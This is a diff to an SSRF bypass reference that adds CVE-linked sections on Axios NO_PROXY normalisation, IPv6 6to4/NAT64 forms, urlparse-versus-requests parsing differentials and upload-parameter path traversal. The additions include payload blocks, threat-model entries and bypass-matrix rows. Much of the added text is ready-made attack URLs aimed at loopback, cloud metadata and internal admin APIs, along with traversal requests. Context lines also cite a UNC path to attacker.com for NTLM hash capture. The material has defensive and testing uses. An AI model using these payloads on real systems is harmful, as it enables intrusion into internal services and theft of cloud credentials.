@@ -2840,11 +2840,146 @@ file:///C:/inetpub/wwwroot/web.config   # IIS config (connection strings, secret
 
 ---
 
+## Axios NO_PROXY Hostname Normalization Bypass (CVE-2025-62718 / CVE-2026-42043)
 
+**Root cause:** Axios evaluates `NO_PROXY` rules using literal string comparison without normalising the hostname first. Non-canonical loopback forms (`localhost.` with a trailing dot, `[::1]` as an IPv6 literal, and any of the 16 million addresses in 127.0.0.0/8 other than 127.0.0.1) are not matched by a NO_PROXY entry of `localhost` or `127.0.0.1`, so the request is forwarded through the configured proxy instead of being sent directly — bypassing any network-level SSRF protection the proxy enforced. CVE-2026-42043 is an incomplete fix for CVE-2025-62718 that still leaves the entire 127.0.0.0/8 subnet except 127.0.0.1 unblocked.
+
+**Bypass logic:** Organisations often configure a corporate SSRF-blocking proxy and exclude localhost/127.0.0.1 via NO_PROXY, trusting direct requests to loopback are harmless. The bypass flips this: by using a non-canonical loopback form, the SSRF request bypasses NO_PROXY matching, routes through the proxy, which then accesses the "internal" host — or, if NO_PROXY is used to mark hosts that should NOT go through a filtering proxy, the non-canonical form skips the filter and reaches the internal service directly.
+
+**Attack chain:** SSRF → non-canonical loopback form bypasses NO_PROXY → internal service or IMDS accessed
+
+**Stack:** Node.js applications using axios < 1.15.1 / 0.31.1 with `NO_PROXY` configured (common in corporate environments routing outbound HTTP through a filtering proxy or in server-side tools enforcing SSRF filters via proxy)
+
+**Payload:**
+```http
+# Trailing-dot hostname (not matched by NO_PROXY=localhost)
+url=http://localhost./admin
+
+# Non-standard loopback (not matched by NO_PROXY=127.0.0.1)
+url=http://127.0.0.2/
+url=http://127.100.200.50/        # any 127.0.0.0/8 address except 127.0.0.1
+
+# IPv6 loopback literal (not matched by NO_PROXY=localhost or 127.0.0.1)
+url=http://[::1]/
+
+# Detection: check if axios version in package.json/package-lock.json
+grep '"axios"' package.json      # look for < 1.15.1 or < 0.31.1
+```
+
+**Source:** CVE-2025-62718, CVE-2026-42043, justappsec.com/news/2026-04-axios-no-proxy-normalization-ssrf
+
+---
+
+## IPv6 Transition Forms SSRF Bypass (CVE-2026-48736 / Symfony + Pydantic pattern)
+
+**Root cause:** SSRF blocklists that enumerate specific CIDR ranges (RFC1918, loopback, link-local, IPv4-mapped `::ffff:`) miss IPv6 transition mechanisms that embed private IPv4 addresses in ostensibly public IPv6 address space. The four affected forms: **6to4** (2002::/16, RFC 3056), **Teredo** (2001::/32, RFC 4380), **NAT64** (64:ff9b::/96, RFC 6052; 64:ff9b:1::/48, RFC 8215), and **IPv4-compatible IPv6** (::/96, RFC 4291 §2.5.5.1). A naive CIDR comparator — which Symfony's `IpUtils::checkIp6()` performed — never extracts the embedded IPv4 from the transition address.
+
+**Bypass logic:** The blocklist checks `http://[2002:7f00:1::]` against `::ffff:0:0/96` (IPv4-mapped) — no match. But the 6to4 address encodes 127.0.0.1 directly in the address: `2002:<high16_of_IPv4>:<low16_of_IPv4>::`. A system that resolves or connects to this address reaches 127.0.0.1.
+
+**Attack chain:** SSRF → 6to4/NAT64/IPv4-compat IPv6 literal → bypasses private-subnet blocklist → internal or IMDS access
+
+**Stack:** PHP (Symfony `NoPrivateNetworkHttpClient` < 6.4.41 / 7.3.x), Python (pydantic-ai, custom validators using `ipaddress` without transition-form handling), Java apps with naive `InetAddress.isLoopbackAddress()` checks
+
+**Payload:**
+```
+# 6to4 (2002::/16): encode IPv4 as two hex pairs in positions 3-4
+# 127.0.0.1 = 0x7f000001 → 7f00:0001
+http://[2002:7f00:1::]/              # 6to4 → 127.0.0.1 (loopback)
+http://[2002:a9fe:a9fe::]/           # 6to4 → 169.254.169.254 (AWS IMDS)
+http://[2002:ac10:0001::]/           # 6to4 → 172.16.0.1 (RFC1918)
+http://[2002:c0a8:0101::]/           # 6to4 → 192.168.1.1 (RFC1918)
+
+# NAT64 (64:ff9b::/96): IPv4 in last 32 bits
+http://[64:ff9b::127.0.0.1]/        # NAT64 → 127.0.0.1
+http://[64:ff9b::169.254.169.254]/  # NAT64 → IMDS
+http://[64:ff9b::a9fe:a9fe]/        # NAT64 hex form → IMDS
+
+# IPv4-compatible IPv6 (::/96) — deprecated but still parsed by many stacks
+http://[::127.0.0.1]/               # IPv4-compatible → 127.0.0.1
+http://[::7f00:1]/                  # hex form → 127.0.0.1
+http://[::169.254.169.254]/         # IPv4-compatible → IMDS
+
+# Python test: does the validator reject these?
+python3 -c "import ipaddress; print(ipaddress.ip_address('2002:7f00:1::').ipv4_mapped)"
+# Returns None — Python's ipv4_mapped only handles ::ffff:, not 6to4
+```
+
+**Source:** CVE-2026-48736 (symfony.com/blog), GHSA-cqp8-fcvh-x7r3 (Pydantic AI), advisories.gitlab.com/pypi/pydantic-ai-slim/CVE-2026-46678
+
+---
+
+## Python urlparse vs requests Parsing Differential (CVE-2026-45400)
+
+**Root cause:** Python's `urllib.parse.urlparse()` and the `requests` library parse certain malformed or specially crafted URLs differently. When an application validates a URL using `urlparse` (extracting hostname for blocklist comparison) and then passes the raw string to `requests.get()` (which uses its own URL parser), the two parsers can disagree on which host is being addressed — allowing an attacker to pass validation while routing to an internal host.
+
+**Bypass logic:** Common forms that create divergence: credential injection (`http://user@internal/` where urlparse sees `user` and `internal` parsed differently), backslash normalization (`http://internal\@allowed.com/` — urlparse may extract `allowed.com`, requests resolves `internal`), and null-byte or whitespace injection. In CVE-2026-45400 (Open WebUI < 0.9.5), a crafted URL bypassed the urlparse-based validator while the requests library made the actual connection to an internal host.
+
+**Attack chain:** SSRF → craft URL where urlparse extracts benign host, requests resolves internal → bypasses Python SSRF filter → internal service / IMDS access
+
+**Stack:** Python web applications using `urlparse` for SSRF validation and `requests`/`httpx` for HTTP (Flask, Django, FastAPI with custom SSRF middleware, Open WebUI < 0.9.5, any LLM tool runner with Python-based URL filtering)
+
+**Payload:**
+```python
+# Credential injection — urlparse may parse user@host as credentials+host differently
+http://allowed.com:80@127.0.0.1/
+http://169.254.169.254@allowed.com/    # urlparse: host=allowed.com | requests: may resolve 169.254.169.254
+
+# Backslash confusion (path separators interpreted differently)
+http://allowed.com\@169.254.169.254/
+
+# Whitespace + fragment differential
+http://127.0.0.1 .allowed.com/
+
+# Test whether a validator is urlparse-based:
+from urllib.parse import urlparse
+urlparse("http://allowed.com:80@127.0.0.1/").hostname  # → '127.0.0.1' (some versions)
+urlparse("http://169.254.169.254@allowed.com/").hostname  # → 'allowed.com'
+
+# Detection: grep application source for urlparse used for security validation
+grep -r "urlparse" . | grep -i "host\|netloc\|block\|allow\|filter"
+```
+
+**Source:** CVE-2026-45400 (CVSS 8.5), nvd.nist.gov/vuln/detail/CVE-2026-45400, infosecurity-magazine.com/news/flaw-open-webui-affects-ai
+
+---
+
+## Path Traversal in Upload Parameters → Internal API SSRF (CVE-2026-9312 pattern)
+
+**Root cause:** Upload endpoints that construct internal backend API request paths by concatenating user-controlled parameters without path normalisation create a path-traversal SSRF: the server-to-server API call is redirected to an unintended internal endpoint. Unlike classic SSRF where the attacker supplies a full URL, here the attacker controls only a path segment — but `../` sequences redirect the internal request past the intended API prefix. CVE-2026-9312 is the GitHub Enterprise Server instance (all versions < 3.22); the pattern is generic.
+
+**Bypass logic:** If the server constructs `https://internal-api.corp/v1/uploads/{user_param}` and `user_param` is not normalised, injecting `../../../admin/settings` redirects to `https://internal-api.corp/admin/settings` — an endpoint that only the server itself (not the user) should access.
+
+**Attack chain:** Unauthenticated request to upload endpoint → path traversal in parameter → server makes internal API call to management/admin path → credential or configuration disclosure
+
+**Stack:** GitHub Enterprise Server (CVE-2026-9312, patched in 3.16.20 / 3.17.17 / 3.18.11 / 3.19.8 / 3.20.4 / 3.21.1); any application constructing backend service URLs from user-controlled path segments without `os.path.normpath()` / `path.resolve()` / `realpath()` validation
+
+**Payload:**
+```
+# Test parameter-based traversal on upload endpoints:
+POST /api/upload?path=../../../admin/config HTTP/1.1
+POST /api/upload?dest=../../internal/secrets HTTP/1.1
+POST /api/upload?filename=../../../../etc/passwd HTTP/1.1
+
+# GitHub Enterprise Server CVE-2026-9312 pattern:
+# Inject into upload endpoint's path parameter — server constructs:
+# internal_api_call("/uploads/" + user_path)
+# user_path = "../../../../internal/admin" → reaches admin API internally
+
+# Detection: look for URL construction from user input in upload handlers
+grep -r "upload\|path\|dest\|filename" . | grep -i "request\|fetch\|http\|url"
+
+# Probe: compare response times / error types on traversal vs valid path
+# Valid: POST /api/upload?path=myfile.zip → 200 / 201
+# Traversal: POST /api/upload?path=../../../admin → different response (500, 403, or data leak)
+```
+
+**Source:** CVE-2026-9312, radar.offseq.com/threat/cve-2026-9312-cwe-918, cyberpress.org/github-enterprise-server-3-20-3-fixes
+
+---
 
 ## Threat Model
 
-> Current patterns as of 2026-Q2. Updated 2026-06-02.
+> Current patterns as of 2026-Q2. Updated 2026-06-03.
 
 **What's being exploited in the wild (2026-06-02):**
 
@@ -3070,6 +3205,38 @@ file:///C:/inetpub/wwwroot/web.config   # IIS config (connection strings, secret
     at the OS layer before application validation. Responder captures the machine's NetNTLMv2
     hash; NTLM relay attacks against the domain controller eliminate the need to crack it.
 
+40. **Axios NO_PROXY bypass (CVE-2025-62718 / CVE-2026-42043) flips corporate proxy SSRF controls** —
+    NO_PROXY rules in axios < 1.15.1 use literal string comparison: `localhost.` (trailing
+    dot), `[::1]`, and any of the 16M addresses in 127.0.0.0/8 other than 127.0.0.1 skip
+    the NO_PROXY check entirely. CVE-2026-42043 is an incomplete fix: the patch from 1.15.0
+    still leaves 127.0.0.0/8 minus 127.0.0.1 unblocked. Affects every Node.js microservice
+    using axios with a corporate SSRF proxy configured. Grep `package.json` for axios
+    < 1.15.1.
+
+41. **IPv6 transition forms (6to4/NAT64/Teredo) bypass every private-subnet blocklist that
+    doesn't extract the embedded IPv4** — CVE-2026-48736 (Symfony) and CVE-2026-46678
+    (Pydantic AI) document the same root cause: CIDR checks against RFC1918/loopback ranges
+    miss `2002:7f00:1::` (6to4 → 127.0.0.1) and `64:ff9b::169.254.169.254` (NAT64 → IMDS).
+    These addresses sit in globally-routable IPv6 space by IANA assignment, so string-based
+    blocklists don't flag them. Any SSRF filter implemented as a CIDR list without
+    transition-form extraction is bypassable. Test every PHP/Python/Java SSRF filter.
+
+42. **Python urlparse vs requests parsing differential (CVE-2026-45400) undermines the most
+    common Python SSRF mitigation pattern** — The standard Python SSRF defence is to call
+    `urlparse(user_url).hostname` and compare against a blocklist, then pass the raw URL
+    to `requests.get()`. Because the two parsers disagree on credential-injected, backslash-
+    normalised, and whitespace-containing URLs, this pattern is systematically bypassable.
+    Open WebUI < 0.9.5 is the disclosed instance (CVSS 8.5, no auth); LangChain, custom AI
+    tool runners, and every Flask/FastAPI app using this pattern is a candidate.
+
+43. **Path traversal in upload/processing endpoint parameters creates internal-to-internal
+    SSRF (CVE-2026-9312 GitHub Enterprise pattern)** — When a server constructs a backend
+    API URL by appending a user-controlled path parameter without normalisation, injecting
+    `../` sequences redirects the server's own internal API call to privileged management
+    endpoints. Attacker never supplies a full URL — only a path fragment. Affects GHES < 3.22
+    and any application that builds internal service URLs from user-supplied path segments.
+    Often overlooked in SSRF testing because most tools probe URL-type parameters only.
+
 ---
 
 ## Bypass Matrix
@@ -3120,6 +3287,10 @@ file:///C:/inetpub/wwwroot/web.config   # IIS config (connection strings, secret
 | Argo CD API server (auth required) | `http://localhost:8083/metrics` — unauthenticated Prometheus endpoint | Port 8083 universally unauthenticated; leaks all repo URLs and cluster API addresses via argocd_app_info |
 | Jupyter Notebook with no token auth | POST `http://localhost:8888/api/kernels` → WebSocket `execute_request` with Python payload | Token disabled in Docker data science images; kernel creation = unauthenticated Python RCE |
 | Windows/.NET app processing URL params | `\\attacker.com\share` or `//attacker.com/share` UNC path | Windows OS resolves UNC before app validation; triggers SMB → NTLMv2 hash capture via Responder |
+| NO_PROXY-protected axios (corporate proxy filters SSRF) | `http://localhost./` (trailing dot), `http://127.0.0.2/`, `http://[::1]/` | CVE-2025-62718 / CVE-2026-42043: non-canonical forms skip NO_PROXY literal comparison; 127.0.0.0/8 except 127.0.0.1 fully bypasses axios < 1.15.1 |
+| Private-subnet blocklist (CIDR/string, no transition-form extraction) | `http://[2002:7f00:1::]/` (6to4→127.0.0.1), `http://[64:ff9b::169.254.169.254]/` (NAT64→IMDS), `http://[::127.0.0.1]/` (IPv4-compat) | CVE-2026-48736: 6to4/NAT64/IPv4-compat embed private IPv4 inside globally-routable IPv6; CIDR check never extracts embedded address |
+| Python urlparse-based SSRF filter (validate with urlparse, request with `requests`) | `http://allowed.com:80@127.0.0.1/`, `http://allowed.com\@169.254.169.254/` | CVE-2026-45400: urlparse and requests disagree on credential-injected and backslash-normalised URLs; most common Python SSRF pattern is bypassable |
+| Upload/processing endpoint building internal backend URL from user path parameter | Inject `../../../admin` in filename/path/dest parameter | CVE-2026-9312 pattern: server constructs internal API URL from user input without normpath(); traversal redirects call to privileged management endpoint |
 
 ---
 
@@ -3185,6 +3356,10 @@ file:///C:/inetpub/wwwroot/web.config   # IIS config (connection strings, secret
 | Argo CD metrics at `localhost:8083` | Port 8083 universally unauthenticated; exposes full GitOps app inventory in Prometheus metric labels | Git repo URL enumeration + K8s cluster API address discovery → source code access or cluster pivot |
 | Jupyter Notebook at `localhost:8888` (data science environments) | Token auth disabled in Docker data science images; `/api/kernels` POST creates Python execution environment | Unauthenticated Python RCE → file reads, IMDS access, reverse shells via Python stdlib |
 | Windows/.NET apps processing URLs (IIS, SharePoint, Exchange, .NET PDF generators) | UNC path (`\\attacker.com\share`) triggers OS-level SMB connection before app validation | NTLMv2 hash capture → offline crack or NTLM relay to domain controller → Active Directory compromise |
+| Node.js services using axios < 1.15.1 with NO_PROXY configured | CVE-2025-62718 / CVE-2026-42043: non-canonical loopback forms skip NO_PROXY literal comparison | Bypass corporate SSRF proxy; reach internal services at entire 127.0.0.0/8 range |
+| PHP apps using Symfony `NoPrivateNetworkHttpClient` < 6.4.41 | CVE-2026-48736: 6to4/NAT64/IPv4-compat IPv6 bypass `IpUtils::PRIVATE_SUBNETS` CIDR checks | SSRF → internal services / IMDS access bypassing Symfony's built-in SSRF protection |
+| Python apps with urlparse-based SSRF validation (Open WebUI < 0.9.5, LLM tool runners) | CVE-2026-45400: credential-injected / backslash URLs diverge between urlparse and requests | Unauthenticated SSRF → internal network, cloud metadata (CVSS 8.5) |
+| GitHub Enterprise Server < 3.22 upload endpoints | CVE-2026-9312: path traversal in upload parameter constructs internal admin API URL | Unauthenticated internal API access → configuration/credential disclosure |
 
 ---
 
